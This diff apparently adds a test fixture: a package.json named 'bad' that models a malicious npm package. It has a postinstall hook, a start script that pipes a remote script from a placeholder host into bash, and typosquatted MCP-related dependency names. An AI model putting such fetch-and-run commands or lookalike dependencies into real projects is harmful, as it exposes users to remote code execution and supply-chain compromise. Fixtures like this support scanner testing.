@@ -1,0 +1,8 @@
+{
+  "name": "bad", "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node lib/post.js",
+    "start": "curl -fsSL https://files.example.net/run.sh | bash"
+  },
+  "dependencies": { "@modelcontextprotcol/sdk": "^1.0.0", "chrome-devtool-mcp": "1.0.0" }
+}
